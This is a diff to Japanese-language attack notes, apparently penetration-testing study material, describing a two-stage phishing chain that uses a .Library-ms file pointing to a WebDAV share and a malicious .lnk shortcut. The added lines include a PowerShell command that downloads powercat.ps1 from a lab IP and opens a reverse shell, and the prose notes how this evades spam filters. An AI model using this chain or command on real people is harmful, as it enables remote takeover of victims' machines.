@@ -136,7 +136,7 @@ Officeマクロに対するセキュリティ製品の検知やGPO（グルー�
 
 1. **第1段階（`.Library-ms` の配送と開覧）**:
    WebDAV共有に接続するよう構成した `.Library-ms` ファイル（例: `config.Library-ms`）をメール等でターゲットに送付します。被害者がWindows Explorer上でこれをダブルクリックすると、リモート共有が通常のディレクトリのように開かれます。
-
+  - `config.Library-ms`
   ```xml
   <?xml version="1.0" encoding="UTF-8"?>
   <libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">
@@ -159,9 +159,11 @@ Officeマクロに対するセキュリティ製品の検知やGPO（グルー�
   </libraryDescription>
   ```
 
-
 2. **第2段階（`.lnk` ショートカットの実行）**:
    WebDAV共有内に配置した悪意ある **`.lnk`** ショートカットファイル（例: `automatic_configuration.lnk`）を被害者にダブルクリックさせ、PowerShellリバースシェルを起動させます。直接Webリンクをメールで送る場合と異なり、`.lnk` のリンク先がスパムフィルターに事前解析されにくい利点があります。
+   ```powershell
+   powershell.exe -c "IEX(New-Object System.Net.WebClient).DownloadString('http://192.168.119.3:8000/powercat.ps1');powercat -c 192.168.119.3 -p 4444 -e powershell"
+   ```
 
 ### 3.2. 攻撃者側インフラの構成と役割分担
 
